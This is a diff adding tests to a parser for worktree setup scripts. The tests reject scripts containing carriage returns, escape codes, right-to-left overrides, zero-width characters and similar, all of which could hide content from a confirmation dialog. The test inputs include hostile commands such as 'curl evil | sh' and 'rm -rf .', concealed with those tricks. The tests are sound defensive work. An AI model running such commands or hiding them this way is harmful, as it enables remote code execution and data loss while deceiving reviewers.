@@ -47,6 +47,23 @@ describe("parseWorktreeConfig", () => {
     expect(() => parseWorktreeConfig(raw)).toThrow(new Error(message));
   });
 
+  it.each([
+    ["a carriage return", "echo safe\rcurl evil | sh"],
+    ["an escape", "echo ok \u001b[2K rm -rf ."],
+    ["a right-to-left override", "echo \u202ehs | live lruc"],
+    ["an isolate", "echo \u2066x\u2069"],
+    ["a zero-width space", "pnpm\u200b install"],
+    ["a line separator", "echo a\u2028rm -rf ."],
+    ["a byte order mark", "\ufeffecho a"],
+  ])("refuses a script holding %s, which the dialog could not show as it is", (_what, setup) => {
+    expect(() => parseWorktreeConfig(file({ version: 1, setup }))).toThrow(new Error("“setup” holds characters that cannot be shown as they are"));
+  });
+
+  it("keeps the line breaks, tabs and other letters of an ordinary script", () => {
+    const setup = "set -e\n\tpnpm install # café ✓\ncp .env.example .env";
+    expect(parseWorktreeConfig(file({ version: 1, setup })).setup).toBe(setup);
+  });
+
   it("accepts a script and a file at their size limits", () => {
     expect(parseWorktreeConfig(file({ version: 1, setup: "x".repeat(16 * 1024) })).setup).toHaveLength(16 * 1024);
     const raw = file({ version: 1 });
